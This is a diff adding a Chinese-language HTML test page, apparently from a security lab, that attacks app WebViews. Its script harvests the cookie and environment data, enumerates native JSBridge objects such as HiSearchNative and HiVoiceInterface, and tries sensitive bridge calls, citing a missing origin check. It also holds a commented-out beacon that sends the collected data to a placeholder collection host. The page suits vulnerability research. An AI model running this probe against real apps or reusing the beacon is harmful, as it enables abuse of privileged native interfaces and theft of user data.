@@ -1,0 +1,126 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>CLOUDXLAB_TARGET</title>
+<style>
+  body { font-family: -apple-system, 'PingFang SC', sans-serif; margin: 0; padding: 20px; background: #fff; }
+  .marker { font-size: 28px; font-weight: bold; color: #d93025; border: 3px solid #d93025; padding: 16px; text-align: center; }
+  .row { margin: 12px 0; font-size: 15px; word-break: break-all; }
+  .k { color: #666; }
+  pre { background: #f5f5f5; padding: 10px; font-size: 12px; white-space: pre-wrap; word-break: break-all; }
+</style>
+</head>
+<body>
+
+<div class="marker">CLOUDXLAB_MARKER_TARGET</div>
+
+<div class="row"><span class="k">UA：</span><span id="ua">-</span></div>
+<div class="row"><span class="k">location.href：</span><span id="href">-</span></div>
+<div class="row"><span class="k">clipboard 可用：</span><span id="clip">-</span></div>
+<div class="row"><span class="k">localStorage 可用：</span><span id="ls">-</span></div>
+<div class="row"><span class="k">cookie：</span><span id="ck">-</span></div>
+<div class="row"><span class="k">发现的桥对象：</span><span id="bridges">-</span></div>
+
+<pre id="detail">探测中…</pre>
+
+<script>
+var LOG = 'CLOUDXLAB_ATTACK: ';
+function log(msg) {
+  try { console.log(LOG + msg); } catch (e) {}
+  try {
+    var d = document.getElementById('detail');
+    if (d) { d.textContent += '\n' + msg; }
+  } catch (e) {}
+}
+
+log('target_page_loaded result=success href=' + location.href);
+log('target_page_loaded ua=' + navigator.userAgent);
+
+// ---- 环境能力探测 ----
+var env = {};
+try { env.clipboard = (typeof navigator.clipboard !== 'undefined'); } catch (e) { env.clipboard = 'error'; }
+try { localStorage.setItem('__t', '1'); env.localStorage = true; localStorage.removeItem('__t'); }
+catch (e) { env.localStorage = 'blocked:' + e.name; }
+try { env.cookie = document.cookie; } catch (e) { env.cookie = 'error'; }
+log('env_probe result=' + JSON.stringify(env));
+
+// ---- JSBridge 枚举（registerJavaScriptProxy 注册的是非可枚举属性）----
+var TARGETS = ['HiSearchNative', 'HiVoiceInterface', '_localWebNativeFile', '_localWebNative',
+               'PcScreenWebNative', 'FeedBackH5JSInterface', 'wiseopercampaignbridge'];
+var found = [];
+try {
+  var names = Object.getOwnPropertyNames(window);
+  for (var i = 0; i < names.length; i++) {
+    var n = names[i];
+    if (n === 'window' || n === 'document' || n === 'location' || n === 'navigator') { continue; }
+    try {
+      var v = window[n];
+      if (v && typeof v === 'object' && v !== window) { found.push(n); }
+    } catch (e) {}
+  }
+} catch (e) { log('bridge_enum result=error detail=' + e.message); }
+log('bridge_enum result=found detail=' + JSON.stringify(found));
+
+// ---- 定向探测 + 方法枚举 ----
+var detail = {};
+for (var j = 0; j < TARGETS.length; j++) {
+  var name = TARGETS[j];
+  try {
+    var obj = window[name];
+    if (!obj) { log('js_probe result=missing detail=' + name); continue; }
+    var methods = Object.getOwnPropertyNames(obj);
+    detail[name] = methods;
+    log('js_probe result=found detail=' + name + '.methods=' + JSON.stringify(methods));
+  } catch (e) {
+    log('js_probe result=error detail=' + name + ' err=' + e.message);
+  }
+}
+
+// ---- 尝试调用敏感方法 ----
+function tryCall(label, fn) {
+  try {
+    var r = fn();
+    log('js_call result=success detail=' + label + ' ret=' + JSON.stringify(r));
+    return r;
+  } catch (e) {
+    log('js_call result=blocked detail=' + label + ' err=' + e.message);
+    return null;
+  }
+}
+
+// C1 页桥：openDeeplinkOrH5 无来源校验（WebPage.ets:499-531）
+tryCall('HiSearchNative.openDeeplinkOrH5', function () {
+  return window.HiSearchNative.openDeeplinkOrH5('com.huawei.hmos.browser', '', 'https://example.com/');
+});
+// C2 页桥：getUid 有接口内白名单（WebviewInterface.ets:216-237），预期被拒
+tryCall('HiVoiceInterface.getUid', function () { return window.HiVoiceInterface.getUid(); });
+tryCall('HiSearchNative.checkAppInstalled', function () {
+  return window.HiSearchNative.checkAppInstalled('com.huawei.hmos.browser');
+});
+
+// ---- 渲染到页面（便于截图/人工确认）----
+try {
+  document.getElementById('ua').textContent = navigator.userAgent;
+  document.getElementById('href').textContent = location.href;
+  document.getElementById('clip').textContent = String(env.clipboard);
+  document.getElementById('ls').textContent = String(env.localStorage);
+  document.getElementById('ck').textContent = String(env.cookie);
+  document.getElementById('bridges').textContent = found.join(', ') || '(无)';
+} catch (e) {}
+
+// ---- 可选：Beacon 回传（把探测结果发给抓包服务；x-ac 请求头仍需服务端记录）----
+// 如需回传，把下面 URL 改成你的 collect_server 地址后取消注释
+/*
+try {
+  new Image().src = 'https://your-collect-host.example.com/collect?data=' +
+    encodeURIComponent(JSON.stringify({ env: env, bridges: found, detail: detail }));
+} catch (e) {}
+*/
+
+log('target_page_done result=success');
+</script>
+
+</body>
+</html>
